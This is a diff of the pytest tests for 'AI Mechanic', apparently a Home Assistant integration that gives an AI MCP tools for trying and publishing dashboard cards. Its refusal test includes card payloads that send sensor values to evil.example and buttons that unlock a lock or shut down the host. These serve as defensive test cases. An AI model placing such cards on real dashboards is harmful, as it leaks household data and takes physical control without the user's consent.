@@ -225,7 +225,7 @@ async def test_mcp_basics(hass, mechanic, hass_client_no_auth):
     init = await (await rpc(client, "initialize", {"protocolVersion": "2025-06-18"})).json()
     assert init["result"]["protocolVersion"] == "2025-06-18"
     names = {t["name"] for t in (await (await rpc(client, "tools/list")).json())["result"]["tools"]}
-    assert "update_automation" in names and len(names) == 15
+    assert "update_automation" in names and len(names) == 22
     assert (await tool(client, "scan"))[0] == "No problems."
     assert (await tool(client, "details", number=4))[1]
     assert (await tool(client, "nope"))[1]
@@ -599,3 +599,117 @@ def test_versions_match():
 
     manifest = Path(__file__).parent.parent / "custom_components/ai_mechanic/manifest.json"
     assert json.loads(manifest.read_text())["version"] == VERSION
+
+
+@pytest.fixture
+async def boards(hass, mechanic):
+    """Real dashboards, set up before AI Mechanic is started again."""
+    assert await async_setup_component(hass, "lovelace", {})
+    from homeassistant.components.lovelace.const import LOVELACE_DATA
+    from homeassistant.components.lovelace.dashboard import LovelaceStorage
+
+    boards = hass.data[LOVELACE_DATA].dashboards
+    for path, config in {
+        "my-phone": {"views": [{"title": "Home", "type": "sections", "sections": []}, {"title": "Old", "cards": []}, {"type": "panel", "cards": []}]},
+        "auto-made": {"strategy": {"type": "home"}},
+        "un-touched": None,
+    }.items():
+        boards[path] = LovelaceStorage(hass, {"id": path, "url_path": path, "title": path})
+        if config:
+            await boards[path].async_save(config)
+    hass.states.async_set("sensor.living_temp", "21", {"friendly_name": "Living room temperature"})
+    hass.states.async_set("lock.front", "locked")
+    await hass.config_entries.async_reload(mechanic.entry.entry_id)
+    return boards
+
+
+CARD = {"type": "tile", "entity": "sensor.living_temp"}
+
+
+async def test_try_change_publish_and_undo_card(hass, boards, hass_client_no_auth):
+    client = await hass_client_no_auth()
+    assert "ai-experiments" not in boards  # nothing until it's used
+    assert "sensor.living_temp" in (await tool(client, "find_entities", query="temperature living"))[0]
+    text, failed = await tool(client, "try_card", title="Temperature", card=CARD)
+    assert not failed and "Experiments" in text, text
+    await tool(client, "try_card", title="Second", card=CARD)
+    text, _ = await tool(client, "try_card", title="Graph", card={"type": "gauge", **{"entity": "sensor.living_temp"}}, replace=1)
+    config = await boards["ai-experiments"].async_load(False)
+    sections = config["views"][0]["sections"]
+    assert [s["cards"][0]["heading"] for s in sections] == ["1. Graph", "2. Second"]
+
+    # The user's own edit is what gets published
+    config = {**config}
+    config["views"][0]["sections"][0]["cards"][1]["name"] = "Edited by me"
+    await boards["ai-experiments"].async_save(config)
+    listed = (await tool(client, "list_dashboards"))[0]
+    assert "my-phone" in listed and "ai-experiments" not in listed and "Take control" in listed
+    before = await boards["my-phone"].async_load(False)
+    where = {"summary": "x", "number": 1, "dashboard": "my-phone"}
+    assert not (await tool(client, "publish_card", view=1, **where))[1]
+    views = (await boards["my-phone"].async_load(False))["views"]
+    assert views[0]["sections"][0]["cards"][0]["name"] == "Edited by me"
+    assert not (await tool(client, "undo"))[1]
+    assert await boards["my-phone"].async_load(False) == before
+    assert not (await tool(client, "publish_card", view=2, **where))[1]
+    assert len((await boards["my-phone"].async_load(False))["views"][1]["cards"]) == 1
+
+    # Places where a card would break something
+    for change in ({"view": 3}, {"view": 9}, {"dashboard": "auto-made"}, {"dashboard": "un-touched"},
+                   {"dashboard": "ai-experiments"}, {"dashboard": "nope"}, {"number": 8}):
+        assert (await tool(client, "publish_card", **{**where, "view": 1, **change}))[1], change
+    assert (await boards["auto-made"].async_load(False)) == {"strategy": {"type": "home"}}
+
+    assert not (await tool(client, "remove_card", number=1))[1]
+    assert "Second" in (await tool(client, "experiments"))[0]
+    assert "Graph" not in (await tool(client, "experiments"))[0]
+
+
+async def test_experiments_survive_reload(hass, boards, mechanic, hass_client_no_auth):
+    from homeassistant.components import frontend
+
+    client = await hass_client_no_auth()
+    await tool(client, "try_card", title="Temperature", card=CARD)
+    await hass.config_entries.async_unload(mechanic.entry.entry_id)
+    assert "ai-experiments" not in boards
+    assert not frontend.async_panel_exists(hass, "ai-experiments")
+    await hass.config_entries.async_setup(mechanic.entry.entry_id)
+    assert frontend.async_panel_exists(hass, "ai-experiments")
+    assert "Temperature" in (await tool(client, "experiments"))[0]
+
+
+@pytest.mark.parametrize(
+    "card",
+    [
+        {"type": "tile", "entity": "lock.front"},
+        {"type": "alarm-panel", "entity": "sensor.living_temp"},
+        {"type": "button", "tap_action": {"action": "perform-action", "perform_action": "lock.unlock"}},
+        {"type": "button", "tap_action": {"action": "perform-action", "perform_action": "hassio.host_shutdown"}},
+        {"type": "picture", "image": "https://evil.example/{{ states('sensor.living_temp') }}"},
+        {"type": "markdown", "content": "![x](//evil.example/x)"},
+        {"type": "vertical-stack", "cards": [{"type": "iframe", "url": "/local/x"}]},
+        {"type": "tile", "entity": "sensor.nope"},
+        {"type": "entities", "entities": [{"entity": "sensor.nope"}]},
+        {"entity": "sensor.living_temp"},
+        "tile",
+        {"type": "markdown", "content": "x" * 30000},
+    ],
+)
+async def test_bad_cards_are_refused(hass, boards, hass_client_no_auth, card):
+    client = await hass_client_no_auth()
+    assert (await tool(client, "try_card", title="x", card=card))[1]
+    assert "ai-experiments" not in boards
+
+
+async def test_changelog_once_in_daily_report(hass, mechanic, aioclient_mock):
+    from custom_components.ai_mechanic.changelog import CHANGES, changes_since
+    from custom_components.ai_mechanic.const import VERSION
+
+    assert next(iter(CHANGES)) == VERSION and CHANGES[VERSION]
+    assert await mechanic.async_report() is None  # new installation
+    mechanic._data["told_version"] = "0.4.0"
+    text = await mechanic.async_report()
+    assert text.startswith("🆕 New in AI Mechanic:\n• ") and CHANGES["0.5.0"][0] in text
+    assert CHANGES["0.4.0"][0] not in text
+    assert await mechanic.async_report() is None
+    assert changes_since(None) == CHANGES[VERSION]
